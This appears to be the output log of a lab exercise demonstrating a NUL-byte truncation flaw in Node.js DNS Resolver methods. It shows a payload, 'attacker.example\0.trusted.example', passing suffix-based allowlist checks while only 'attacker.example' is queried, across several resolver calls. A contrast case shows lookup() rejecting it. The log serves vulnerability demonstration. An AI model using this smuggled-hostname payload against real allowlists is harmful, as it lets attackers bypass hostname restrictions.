@@ -1,0 +1,121 @@
+﻿=== Lab 2: CVE-2026-105482 DNS NUL-Byte Truncation ===
+Runtime: Node.js v24.22.0 on linux/x64
+Local mock UDP DNS server listening on 127.0.0.1:51289
+
+[Allowlist check] payload="attacker.example\u0000.trusted.example" length=33
+  payload.endsWith('.trusted.example') -> true
+  /\.trusted\.example$/.test(payload)  -> true
+
+[Control: promises.Resolver#resolve4("app.trusted.example")] -> RESOLVED
+  result: ["198.51.100.10"]
+  wireQueriesSent: [{"wireQname":"app.trusted.example","qtype":1,"wireQnameHex":"6170702e747275737465642e6578616d706c65"}]
+[Attack 1: promises.Resolver#resolve4("attacker.example\0.trusted.example")] -> RESOLVED
+  result: ["203.0.113.42"]
+  wireQueriesSent: [{"wireQname":"attacker.example","qtype":1,"wireQnameHex":"61747461636b65722e6578616d706c65"}]
+[Attack 2: promises.Resolver#resolveTxt("attacker.example\0.trusted.example")] -> RESOLVED
+  result: [["wire-qname=attacker.example"]]
+  wireQueriesSent: [{"wireQname":"attacker.example","qtype":16,"wireQnameHex":"61747461636b65722e6578616d706c65"}]
+[Attack 3: callback dns.Resolver#resolve4("attacker.example\0.trusted.example")] -> RESOLVED
+  result: ["203.0.113.42"]
+  wireQueriesSent: [{"wireQname":"attacker.example","qtype":1,"wireQnameHex":"61747461636b65722e6578616d706c65"}]
+[Attack 4: promises.Resolver#reverse("203.0.113.42\0.ignored")] -> RESOLVED
+  result: ["attacker-ptr.example"]
+  wireQueriesSent: [{"wireQname":"42.113.0.203.in-addr.arpa","qtype":12,"wireQnameHex":"34322e3131332e302e3230332e696e2d616464722e61727061"}]
+[Attack 5: Resolver#setLocalAddress("127.0.0.1\0.ignored")] -> RESOLVED
+  result: "setLocalAddress accepted without error"
+  wireQueriesSent: []
+[Contrast: dns.promises.lookup("attacker.example\0.trusted.example")] -> REJECTED
+  error: ERR_INVALID_ARG_VALUE (TypeError): The argument 'hostname' must be a string without null bytes. Received 'attacker.example\x00.trusted.example'
+  wireQueriesSent: []
+
+=== JSON SUMMARY ===
+[
+  {
+    "label": "Control: promises.Resolver#resolve4(\"app.trusted.example\")",
+    "outcome": "RESOLVED",
+    "value": [
+      "198.51.100.10"
+    ],
+    "wireQueriesSent": [
+      {
+        "wireQname": "app.trusted.example",
+        "qtype": 1,
+        "wireQnameHex": "6170702e747275737465642e6578616d706c65"
+      }
+    ]
+  },
+  {
+    "label": "Attack 1: promises.Resolver#resolve4(\"attacker.example\\0.trusted.example\")",
+    "outcome": "RESOLVED",
+    "value": [
+      "203.0.113.42"
+    ],
+    "wireQueriesSent": [
+      {
+        "wireQname": "attacker.example",
+        "qtype": 1,
+        "wireQnameHex": "61747461636b65722e6578616d706c65"
+      }
+    ]
+  },
+  {
+    "label": "Attack 2: promises.Resolver#resolveTxt(\"attacker.example\\0.trusted.example\")",
+    "outcome": "RESOLVED",
+    "value": [
+      [
+        "wire-qname=attacker.example"
+      ]
+    ],
+    "wireQueriesSent": [
+      {
+        "wireQname": "attacker.example",
+        "qtype": 16,
+        "wireQnameHex": "61747461636b65722e6578616d706c65"
+      }
+    ]
+  },
+  {
+    "label": "Attack 3: callback dns.Resolver#resolve4(\"attacker.example\\0.trusted.example\")",
+    "outcome": "RESOLVED",
+    "value": [
+      "203.0.113.42"
+    ],
+    "wireQueriesSent": [
+      {
+        "wireQname": "attacker.example",
+        "qtype": 1,
+        "wireQnameHex": "61747461636b65722e6578616d706c65"
+      }
+    ]
+  },
+  {
+    "label": "Attack 4: promises.Resolver#reverse(\"203.0.113.42\\0.ignored\")",
+    "outcome": "RESOLVED",
+    "value": [
+      "attacker-ptr.example"
+    ],
+    "wireQueriesSent": [
+      {
+        "wireQname": "42.113.0.203.in-addr.arpa",
+        "qtype": 12,
+        "wireQnameHex": "34322e3131332e302e3230332e696e2d616464722e61727061"
+      }
+    ]
+  },
+  {
+    "label": "Attack 5: Resolver#setLocalAddress(\"127.0.0.1\\0.ignored\")",
+    "outcome": "RESOLVED",
+    "value": "setLocalAddress accepted without error",
+    "wireQueriesSent": []
+  },
+  {
+    "label": "Contrast: dns.promises.lookup(\"attacker.example\\0.trusted.example\")",
+    "outcome": "REJECTED",
+    "error": {
+      "name": "TypeError",
+      "code": "ERR_INVALID_ARG_VALUE",
+      "message": "The argument 'hostname' must be a string without null bytes. Received 'attacker.example\\x00.trusted.example'"
+    },
+    "wireQueriesSent": []
+  }
+]
